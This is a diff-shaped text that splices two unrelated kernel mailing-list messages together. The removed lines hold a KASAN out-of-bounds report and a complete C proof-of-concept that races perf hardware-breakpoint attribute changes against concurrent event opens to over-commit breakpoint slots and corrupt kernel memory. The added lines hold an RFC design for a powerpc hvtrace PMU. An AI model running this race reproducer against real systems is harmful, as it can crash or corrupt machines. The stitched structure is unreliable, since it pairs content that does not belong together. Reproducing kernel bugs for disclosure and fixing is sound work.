- do_el0_svc (arch/arm64/kernel/syscall.c:140)
- el0_svc (arch/arm64/kernel/entry-common.c:797)
- el0t_64_sync_handler (arch/arm64/kernel/entry-common.c:816)
- el0t_64_sync (arch/arm64/kernel/entry.S:606)
+3. Earlier attempt, and what review said
+========================================
 
-The buggy address belongs to the object at fff000000703d400
- which belongs to the cache kmalloc-16 of size 16
-The buggy address is located 0 bytes to the right of
- allocated 16-byte region [fff000000703d400, fff000000703d410)
-```
+An earlier series (V5) attempted to manage the hypervisor trace directly
+through existing PMU callbacks and perf counter interfaces:
 
-With the patch applied, 10,000 attempts (`./poc 10000 0 4`) complete
-with 0 over-commits, 0 warnings, and 0 KASAN reports.
+  - It invoked H_HTM hcalls directly inside PMU callbacks (such as
+    pmu->start(), pmu->stop() and pmu->read()).
+  - It used pmu->read() to stop hardware tracing on its first call and
+    used event->count as a flow-control flag to signal completion to
+    userspace.
+  - It mapped one target per CPU to schedule trace collection.
+  - It dumped trace chunks directly from the hardware allocated trace
+    buffer to the AUX buffer, without zeroed bounce buffers or stream
+    framing.
 
-Complete PoC:
+  time --->
 
-```c
-/*
- * Build: gcc -O2 -Wall -Wextra -pthread -o poc poc.c
- * Run:   ./poc 1000 0 4
- */
-#define _GNU_SOURCE
+  perf_event_open   pmu->start()           pmu->read() polling loop
+  (CONFIGURE)       (START hcall)          - 1st call: issues STOP hcall
+                    [Atomic / IRQs off!]   - loops DUMP_DATA hcall into AUX
+                                           - sets event->count as done flag
+                                           [Sleeping hcalls in atomic ctx!]
+      |                  |                              |
+      v                  v                              v
+  ----+------------------+==============================+------------->
+                         |          tracing             |
+                                                        ^
+                                              pmu->read() drains &
+                                              signals via event->count
 
-#include <errno.h>
-#include <grp.h>
-#include <linux/hw_breakpoint.h>
-#include <linux/perf_event.h>
-#include <pthread.h>
-#include <sched.h>
-#include <stdatomic.h>
-#include <stdint.h>
-#include <stdio.h>
-#include <stdlib.h>
-#include <string.h>
-#include <sys/ioctl.h>
-#include <sys/mount.h>
-#include <sys/reboot.h>
-#include <sys/stat.h>
-#include <sys/syscall.h>
-#include <sys/types.h>
-#include <sys/wait.h>
-#include <unistd.h>
+Review feedback and analysis highlighted architectural issues:
 
-#ifndef PERF_EVENT_IOC_MODIFY_ATTRIBUTES
-#define PERF_EVENT_IOC_MODIFY_ATTRIBUTES _IOW('$', 11, struct perf_event_attr *)
-#endif
+  - Breaking perf semantics: using pmu->read() to copy the trace data to
+    the AUX buffer, and event->count for flow control (rather than a real
+    counter) and trace draining, is not the standard perf ABI.
+  - Misuse of PMU callbacks: PMU callbacks run in atomic context with
+    interrupts disabled, whereas H_HTM hcalls can sleep or return busy
+    statuses requiring sleep-and-retry delays.
+  - CPU scaling limits: tying one target per CPU limits the number of
+    traced targets to the system CPU count.
 
-#define BASE_W 3
-#define EXTRA_X 2
-#define MAX_ATTEMPTS 200000
-#ifndef DEFAULT_ATTEMPTS
-#define DEFAULT_ATTEMPTS MAX_ATTEMPTS
-#endif
-#ifndef DEFAULT_LOAD
-#define DEFAULT_LOAD 0
-#endif
-#ifndef DEFAULT_OPENERS
-#define DEFAULT_OPENERS 4
-#endif
+The V5 threads:
 
-static volatile unsigned long long bp_target __attribute__((aligned(8)));
-static atomic_int modifier_go;
-static atomic_int opener_go;
-static atomic_int modifier_ready;
-static atomic_int opener_ready;
-static atomic_int modifier_entered;
-static atomic_int stop_load;
-static int target_tid;
-static int modifier_cpu;
-static int opener_cpu;
-static int online_cpus;
+  kernel series, cover letter and automated review:
+    https://lore.kernel.org/linux-perf-users/20260807143734.1224-1-atrajeev@linux.ibm.com/
+  tools series, review by Adrian Hunter:
+    https://lore.kernel.org/linux-perf-users/E6D386A3-2F22-44F3-A17D-600CD9379361@linux.ibm.com/
 
-struct modifier_arg {
-int fd;
-int rc;
-int err;
-};
+4. The proposed design
+======================
 
-struct opener_arg {
-int fd;
-int err;
-int cpu;
-};
+To address the review feedback, the proposed design restructures the PMU
+and tools around the standard perf AUX architecture:
 
-static void cpu_relax(void)
-{
-#if defined(__aarch64__)
-__asm__ __volatile__("yield" ::: "memory");
-#elif defined(__x86_64__) || defined(__i386__)
-__asm__ __volatile__("pause" ::: "memory");
-#else
-atomic_signal_fence(memory_order_seq_cst);
-#endif
-}
+  1. Groups and AUX area: A synthetic "session event" acts as the group
+     leader and owns the AUX buffer, while member events specify the
+     hardware trace targets (up to 256 per session).
+  2. Asynchronous drain: All H_HTM hcalls are moved out of atomic PMU
+     callbacks into a dedicated workqueue item executing in process
+     context.
+  3. Standard AUX output and completion: AUX buffer writes happen from
+     the work item rather than inside pmu->read(), and completion is
+     signaled via in-band stream records instead of event->count flags.
+  4. Coordinated tools lifecycle: When recording stops, perf disables only
+     the target events while keeping the session event active; this
+     ensures the AUX-owning event remains enabled while the PMU drains
+     and writes trace data into the AUX buffer.
+  5. Framed stream format: Dumps are framed into self-describing records
+     with sequence numbers, lengths and CRC-32C checksums for integrity.
 
-static void pin_cpu(int cpu)
-{
-cpu_set_t set;
+  perf record (userspace)               hvtrace driver (kernel)
+  -----------------------               -----------------------
 
-if (cpu < 0)
-return;
-CPU_ZERO(&set);
-CPU_SET(cpu, &set);
-if (sched_setaffinity(0, sizeof(set), &set) < 0)
-fprintf(stderr, "[!] sched_setaffinity(cpu=%d): %s\n", cpu,
-strerror(errno));
-}
+  1. Setup
+     - Open session leader (AUX sink) -> Allocates session & bounce buffer
+     - Open target events (1..N)      -> Issues H_HTM(CONFIGURE) per target
 
-static void make_attr(struct perf_event_attr *attr, unsigned int bp_type)
-{
-memset(attr, 0, sizeof(*attr));
-attr->size = sizeof(*attr);
-attr->type = PERF_TYPE_BREAKPOINT;
-attr->bp_type = bp_type;
-attr->bp_addr = (uintptr_t)&bp_target;
-attr->bp_len = HW_BREAKPOINT_LEN_4;
-attr->disabled = 1;
-attr->exclude_kernel = 1;
-attr->exclude_hv = 1;
-}
+  2. Trace Window
+     - Enable event group             -> pmu->start() marks session running
+                                         Worker issues H_HTM(START)
+     - Workload runs...                  (Hypervisor traces hardware)
 
-static int open_bp(unsigned int bp_type, pid_t pid)
-{
-struct perf_event_attr attr;
+  3. Stop & Drain
+     - Workload ends (or duration_ms)
+     - stop_trace() disables targets  -> Worker detects targets stopped:
+       (Session leader stays enabled)      Issues H_HTM(STOP) per target
+     - Polls AUX ring (drain_status)  -> Worker loops H_HTM(DUMP_DATA):
+                                           Frames DATA/END records
+                                           Pushes slices to AUX ring
+                                           Issues H_HTM(DECONFIGURE)
+                                         Worker writes SESSION_END
+     - Drains AUX data to perf.data
+     - Disables session leader        -> Closes session & frees buffers
 
-make_attr(&attr, bp_type);
-return (int)syscall(__NR_perf_event_open, &attr, pid, -1, -1, 0UL);
-}
+4.1 Events
 
-static int modify_bp(int fd, unsigned int bp_type)
-{
-struct perf_event_attr attr;
+  config:0-7     htm_type         [ 0 session, 1 nest, 2 core ]
+  config:8-23    nodeindex
+  config:24-39   nodalchipindex
+  config:40-55   coreindexonchip  [ core targets only ]
+  config1:0-31   duration_ms      [ session event only, 0 = no limit ]
+  config1:32     nowrap           [ session event only ]
 
-make_attr(&attr, bp_type);
-return ioctl(fd, PERF_EVENT_IOC_MODIFY_ATTRIBUTES, &attr);
-}
+event_init() rules: every event is opened on the CPU named in the PMU's
+cpumask attribute, with no task; frequency mode and inherit are refused;
+the caller must be perfmon_capable(). The session event must be a group
+leader, a target event a member of that group, opened before the group
+is first enabled. One session at a time (-EBUSY), at most 256 targets
+(-E2BIG), no target twice (-EEXIST).
 
-static void *modifier_thread(void *opaque)
-{
-struct modifier_arg *arg = opaque;
+CONFIGURE is issued when a target event is opened, so a target that does
+not exist or is in use (for instance by htmdump) makes perf_event_open()
+fail, with an errno derived from the hcall status (H_STATE/H_BUSY ->
+EBUSY, H_PARAMETER/H_Pn -> EINVAL, H_AUTHORITY -> EPERM, H_FUNCTION and
+H_NOT_AVAILABLE -> EOPNOTSUPP).
 
-pin_cpu(modifier_cpu);
-atomic_store_explicit(&modifier_ready, 1, memory_order_release);
-while (!atomic_load_explicit(&modifier_go, memory_order_acquire))
-cpu_relax();
-atomic_store_explicit(&modifier_entered, 1, memory_order_release);
-errno = 0;
-arg->rc = modify_bp(arg->fd, HW_BREAKPOINT_W);
-arg->err = errno;
-return NULL;
-}
+4.2 Trace window and workqueue lifecycle
 
-static void *opener_thread(void *opaque)
-{
-struct opener_arg *arg = opaque;
+All sleeping H_HTM operations (START, STOP, DUMP_DATA, DECONFIGURE) run
+asynchronously in a per-CPU work item (system_percpu_wq) in process
+context. The PMU callbacks only update state flags and trigger the worker:
 
-pin_cpu(arg->cpu);
-atomic_fetch_add_explicit(&opener_ready, 1, memory_order_release);
-while (!atomic_load_explicit(&opener_go, memory_order_acquire))
-cpu_relax();
-errno = 0;
-arg->fd = open_bp(HW_BREAKPOINT_W, target_tid);
-arg->err = errno;
-return NULL;
-}
+  - Starting the trace: When the session event is scheduled in,
+    pmu->start() marks the session as running and queues the work item
+    via irq_work. The work item then issues the START hcall on every
+    configured target.
+  - Stopping the trace: When perf finishes recording (or when duration_ms
+    expires), perf disables the target events. The worker detects that
+    target events are disabled (event->state < INACTIVE) and issues the
+    STOP hcall for each target.
+  - Merely scheduled out: An event being temporarily scheduled out leaves
+    event->state as INACTIVE (not disabled), so the worker does not stop
+    tracing.
+  - Transition to drain: Once all targets are stopped, the worker
+    advances the session state to the DRAIN phase.
 
-static void *load_thread(void *opaque)
-{
-volatile unsigned long x = (uintptr_t)opaque;
+4.3 Drain
 
-pin_cpu(modifier_cpu);
-while (!atomic_load_explicit(&stop_load, memory_order_relaxed)) {
-x ^= x + 0x9e3779b97f4a7c15ULL;
-x = (x << 7) | (x >> 57);
-}
-return (void *)x;
-}
+When every target has stopped, a work item bound to the session CPU dumps
+the targets one after the other:
 
-static void close_fd(int *fd)
-{
-if (*fd >= 0) {
-close(*fd);
-*fd = -1;
-}
-}
+  for each target:
+      repeat:
+          zero the bounce buffer                (1 MB by default)
+          dump_data(bounce, size, offset)       may sleep
+          build a DATA record header, CRC the payload
+          copy header and payload into the AUX area, in transactions
+          of at most 256 KB, IRQs off, under a raw spinlock
+      until H_SUCCESS or an error
+      write the END record; DECONFIGURE the target
+  write the SESSION_END record
 
-static int run_race(int attempts, int load_count, int opener_count)
-{
-pthread_t load[16];
-int wfd[BASE_W] = { -1, -1, -1 };
-int xfd = -1;
-int xextra[EXTRA_X] = { -1, -1 };
-int i, a;
+Why the workqueue copies in short slices under a lock: The work item
+writes to the AUX buffer in transactions of at most 256 KB under aux_lock
+with IRQs disabled. If the perf core disables the session event,
+pmu->stop() runs asynchronously and must ensure that no AUX transaction
+remains open before the AUX buffer is freed. pmu->stop() only acquires
+aux_lock, clears the running flag, and returns. By having the workqueue
+copy in small 256 KB slices, pmu->stop() is held up for at most one
+slice, and subsequent copies are stopped immediately. The sleeping
+DUMP_DATA hcall executes outside the lock.
 
-if (load_count > (int)(sizeof(load) / sizeof(load[0])))
-load_count = sizeof(load) / sizeof(load[0]);
-if (opener_count < 1)
-opener_count = 1;
-if (opener_count > 16)
-opener_count = 16;
+Why the work runs on the session CPU: perf_aux_output_end() writes a
+PERF_RECORD_AUX to the session event's main ring buffer, which has one
+writer CPU.
 
-atomic_store(&stop_load, 0);
-for (i = 0; i < load_count; i++)
-if (pthread_create(&load[i], NULL, load_thread,
-  (void *)(uintptr_t)i)) {
-perror("pthread_create(load)");
-return 2;
-}
+A ring that is never completely full: perf_aux_output_begin() disables
+the event if it finds no room. The driver writes only while more than a
+page is free, in units of 128 bytes, and otherwise looks again 1 ms later.
 
-for (i = 0; i < BASE_W; i++) {
-wfd[i] = open_bp(HW_BREAKPOINT_W, 0);
-if (wfd[i] < 0) {
-printf("[-] base W[%d]: %s\n", i, strerror(errno));
-goto fail;
-}
-}
-xfd = open_bp(HW_BREAKPOINT_X, 0);
-if (xfd < 0) {
-printf("[-] base X: %s\n", strerror(errno));
-goto fail;
-}
-for (i = 0; i < EXTRA_X; i++) {
-xextra[i] = open_bp(HW_BREAKPOINT_X, 0);
-if (xextra[i] < 0)
-break;
-}
-printf("[*] target tid=%d, base=3W+1X, extra_x=%d, attempts=%d,
-openers=%d, load=%d\n",
-      target_tid, i, attempts, opener_count, load_count);
+5. The AUX stream format
+========================
 
-for (a = 0; a < attempts; a++) {
-pthread_t mod_th, open_th[16];
-int mod_started = 0;
-struct modifier_arg mod = { .fd = xfd, .rc = -1, .err = 0 };
-struct opener_arg open_arg[16];
-int nopen = 0, hit = 0;
+The AUX area contains a framed stream of records:
 
-atomic_store(&modifier_go, 0);
-atomic_store(&opener_go, 0);
-atomic_store(&modifier_ready, 0);
-atomic_store(&opener_ready, 0);
-atomic_store(&modifier_entered, 0);
-for (i = 0; i < opener_count; i++) {
-open_arg[i].fd = -1;
-open_arg[i].err = 0;
-/* Keep all opener threads off the modifier CPU when possible. */
-open_arg[i].cpu = online_cpus > 1 ?
-1 + (i % (online_cpus - 1)) : 0;
-if (pthread_create(&open_th[i], NULL, opener_thread,
-  &open_arg[i]))
-goto join_fail;
-nopen++;
-}
-if (pthread_create(&mod_th, NULL, modifier_thread, &mod))
-goto join_fail;
-mod_started = 1;
-while (!atomic_load_explicit(&modifier_ready, memory_order_acquire))
-cpu_relax();
-while (atomic_load_explicit(&opener_ready, memory_order_acquire) <
-      nopen)
-cpu_relax();
+  DATA..DATA END(t0)  DATA..DATA END(t1)  ...  END(tN-1)  SESSION_END
 
-/* The modifier gets a userspace head start, then all already-running
-* openers are released together.  No timed sleep is used. */
-atomic_store_explicit(&modifier_go, 1, memory_order_release);
-while (!atomic_load_explicit(&modifier_entered, memory_order_acquire))
-cpu_relax();
-atomic_store_explicit(&opener_go, 1, memory_order_release);
+  - DATA: Contains a 128-byte header (target index, offset, payload
+    length, sequence number, CRC-32C) followed by the raw trace payload.
+  - END: Marks completion of a target with its total byte count and
+    status.
+  - SESSION_END: Final record confirming all targets finished, carrying
+    session-wide record and byte totals.
 
-pthread_join(mod_th, NULL);
-for (i = 0; i < nopen; i++)
-pthread_join(open_th[i], NULL);
-for (i = 0; i < nopen; i++)
-if (open_arg[i].fd >= 0)
-hit++;
+The stream is complete when a valid SESSION_END record is read matching
+the preceding totals. A truncated or corrupted stream is detected by
+header and payload CRCs. The raw trace data is saved in hardware format;
+decoding the hardware trace format itself is left to post-processing
+tools.
 
-if (hit && mod.rc == 0) {
-printf("[+] HIT attempt=%d: %d extra W event(s), X->W modify succeeded\n",
-      a, hit);
-printf("[+] closing an extra W; vulnerable kernels should report
-count[4] OOB\n");
-for (i = 0; i < nopen; i++)
-if (open_arg[i].fd >= 0) {
-close(open_arg[i].fd);
-open_arg[i].fd = -1;
-break;
-}
-for (i = 0; i < nopen; i++)
-close_fd(&open_arg[i].fd);
-for (i = 0; i < BASE_W; i++)
-close_fd(&wfd[i]);
-for (i = 0; i < EXTRA_X; i++)
-close_fd(&xextra[i]);
-close_fd(&xfd);
-atomic_store(&stop_load, 1);
-for (i = 0; i < load_count; i++)
-pthread_join(load[i], NULL);
-return 0;
-}
+6. perf tools side
+==================
 
-for (i = 0; i < nopen; i++)
-close_fd(&open_arg[i].fd);
-if (mod.rc == 0 && modify_bp(xfd, HW_BREAKPOINT_X) < 0) {
-printf("[-] restore X at attempt %d: %s\n", a,
-      strerror(errno));
-goto fail;
-}
-if ((a + 1) % 1000 == 0)
-printf("[*] attempts=%d (extra=%d, modify=%s)\n", a + 1,
-      hit, mod.rc ? strerror(mod.err) : "ok");
-continue;
+Three optional callbacks in struct auxtrace_record. A PMU without them
+sees no change:
 
-join_fail:
-/* Release any threads already created before taking the common cleanup. */
-atomic_store(&modifier_go, 1);
-atomic_store(&opener_go, 1);
-if (mod_started)
-pthread_join(mod_th, NULL);
-for (i = 0; i < nopen; i++)
-pthread_join(open_th[i], NULL);
-for (i = 0; i < nopen; i++)
-close_fd(&open_arg[i].fd);
-goto fail;
-}
+  int  (*stop_trace)(itr)     end the trace without disabling the AUX
+                              area event; 1 = data still to come
+  void (*aux_saved)(itr, cpu, data, len)
+                              called with each piece of AUX data after
+                              perf has written it to the output
+  enum auxtrace_drain (*drain_status)(itr)
+                              NONE, PENDING, DONE or FAILED
 
-printf("[-] no hit in %d attempts\n", attempts);
-fail:
-for (i = 0; i < BASE_W; i++)
-close_fd(&wfd[i]);
-for (i = 0; i < EXTRA_X; i++)
-close_fd(&xextra[i]);
-close_fd(&xfd);
-atomic_store(&stop_load, 1);
-for (i = 0; i < load_count; i++)
-pthread_join(load[i], NULL);
-return 1;
-}
+"perf record", when told to stop, calls stop_trace(). For hvtrace,
+stop_trace() disables all target member events while keeping the AUX
+session leader event enabled. If data is still to come, perf record
+continues reading the ring buffers with a 100 ms poll timeout until
+drain_status() reports DONE or FAILED (or the user signals stop again),
+and only then disables the session leader event. During that time it
+reads the eventfd written by the signal handler so the poll does not
+return immediately. With no workload, a DONE before any stop signal
+(duration_ms) ends the recording; with a workload, perf stops it with
+SIGTERM without reporting SIGTERM as its own exit signal. If the trace
+data was not fully saved, perf record exits non-zero.
 
-static void child_main(int attempts, int load_count, int opener_count)
-{
-long ncpu;
-int rc;
+The hvtrace support planned (tools/perf/arch/powerpc/util/hvtrace.c):
 
-printf("[*] uid=%d gid=%d\n", getuid(), getgid());
-ncpu = sysconf(_SC_NPROCESSORS_ONLN);
-if (ncpu < 1)
-ncpu = 1;
-online_cpus = (int)ncpu;
-modifier_cpu = 0;
-opener_cpu = ncpu > 1 ? 1 : 0;
-pin_cpu(opener_cpu);
-target_tid = (int)syscall(SYS_gettid);
-rc = run_race(attempts, load_count, opener_count);
-printf("[*] race result=%d\n", rc);
-fflush(stdout);
-_exit(rc);
-}
+  - system-wide only; no snapshot, sample or --threads mode
+  - adds hvtrace/htm_type=0/ unless the user gave one, makes it the group
+    leader and first in the list (the AUX area is mapped on the first
+    event of a CPU), pins it, sets aux_watermark to a quarter of the area
+  - default AUX area 64 MB, at least 4 pages
+  - sets freq=0 and sample_period=1 on every hvtrace event (avoids
+    per-tick frequency adjustment restarting the session event)
+  - stop_trace disables only the target events; aux_saved feeds the
+    stream parser; drain_status is DONE at a valid SESSION_END, FAILED
+    on a bad stream or after hvtrace.timeout seconds (perf config,
+    default 60) without data
 
-int main(int argc, char **argv)
-{
-int attempts = DEFAULT_ATTEMPTS;
-int load_count = DEFAULT_LOAD;
-int opener_count = DEFAULT_OPENERS;
-pid_t pid;
-int status;
+Which CPU: the PMU has a cpumask, so with -a the events open on that CPU
+only, and with -C on another CPU event_init() returns EINVAL.
 
-if (argc > 1)
-attempts = atoi(argv[1]);
-if (argc > 2)
-load_count = atoi(argv[2]);
-if (argc > 3)
-opener_count = atoi(argv[3]);
-if (attempts < 1)
-attempts = 1;
-if (attempts > MAX_ATTEMPTS)
-attempts = MAX_ATTEMPTS;
-if (load_count < 0)
-load_count = 0;
-if (opener_count < 1)
-opener_count = 1;
-setvbuf(stdout, NULL, _IONBF, 0);
+7. Design in one picture
+========================
 
-if (getpid() == 1) {
-mkdir("/proc", 0755);
-mkdir("/sys", 0755);
-mount("none", "/proc", "proc", 0, NULL);
-mount("none", "/sys", "sysfs", 0, NULL);
-}
+  perf record -a \
+      -e hvtrace/htm_type=1,nodeindex=0,nodalchipindex=0/ \
+      -e hvtrace/htm_type=2,nodeindex=0,nodalchipindex=0,coreindexonchip=3/
 
-pid = fork();
-if (pid == 0) {
-if (getuid() == 0 &&
-   (setgroups(0, NULL) || setgid(1000) || setuid(1000))) {
-perror("drop privileges");
-_exit(111);
-}
-child_main(attempts, load_count, opener_count);
-}
-if (pid < 0) {
-perror("fork");
-return 1;
-}
-waitpid(pid, &status, 0);
-printf("[*] child status=%#x\n", status);
-if (getpid() == 1) {
-sync();
-reboot(RB_AUTOBOOT);
-}
-return WIFEXITED(status) ? WEXITSTATUS(status) : 1;
-}
-```
+  one group, opened on the CPU in
+  /sys/bus/event_source/devices/hvtrace/cpumask
 
-Thanks,
-Weiming
+  +-------------------------------------------+
+  | session event  hvtrace/htm_type=0/        |  leader, pinned,
+  |   owns the AUX area                       |  added by perf
+  +-------------------------------------------+
+  | target event   nest node 0 chip 0         |  member
+  | target event   core node 0 chip 0 core 3  |  member
+  +-------------------------------------------+
+
+  time --->
+
+  perf_event_open   enable          perf told        SESSION_END    close
+  (CONFIGURE)       (START)         to stop          read
+      |               |                |                |             |
+      v               v                v                v             v
+  ----+---------------+================+----------------+-------------+--
+                      |   tracing      | DUMP into AUX  |             |
+                      |                | DECONFIGURE    |             |
+                                       ^                ^
+                         perf disables the     perf disables the
+                         target events only    session event, closes
+
+  The session event stays enabled after the trace has stopped, so the
+  driver can still write the dump into its AUX area. perf disables it once
+  the stream says it is complete.
+
+A working implementation of both sides, to look at while reading this, is
+in these branches (5 patches each, not yet posted as patches):
+
+  kernel: https://github.com/atrajeev/linux/tree/hvtrace_pmu_kernel
+  tools:  https://github.com/atrajeev/linux/tree/hvtrace_pmu_tools
+
+8. Alternatives considered
+==========================
+
+  - One event per CPU: a target is a node, chip or core, not a CPU. This
+    is what V5 did.
+  - Dumping straight into the AUX pages without a bounce buffer: the
+    length is unknown until H_SUCCESS, so a header could not precede
+    page-aligned payload and framing would be probabilistic.
+  - read() or a counter as the completion signal: rejected, completion is
+    in the stream.
+  - A sysfs status file with sysfs_notify(): new ABI, and no PMU in the
+    tree has a live status file.
+  - A new PERF_RECORD_AUX flag for "no more data": a uAPI change for one
+    PMU, and perf record does not read main-ring records while recording.
+  - Reusing PERF_AUX_FLAG_TRUNCATED as the end marker: every tool would
+    report lost AUX data.
+  - perf disabling all events and then enabling the session event again:
+    the data must come while the event is still enabled.
+  - Task mode, node or chip masks, a driver-side target list: the units
+    are hardware, and the command line should define the session.
+
+9. What I am seeking feedback on
+================================
+
+I am seeking feedback on the redesigned architecture before posting the
+series for review:
+
+  - Workqueue approach: Is using a dedicated per-CPU work item in process
+    context to execute sleeping H_HTM hcalls (START, STOP, DUMP_DATA) and
+    stream data into the AUX buffer the right approach for this PMU?
+  - PMU group structure: Is the split into a synthetic "session event"
+    leader owning the AUX area plus target member events the right model?
+  - Selective disable: Is it acceptable that perf disables only the target
+    events to stop tracing, while keeping the session leader enabled to
+    receive the AUX data from the work item?
+  - Generic perf record changes: Are the three auxtrace_record callbacks
+    and the perf-added pinned session event acceptable additions to
+    generic "perf record"?
+
+Thanks
+Athira
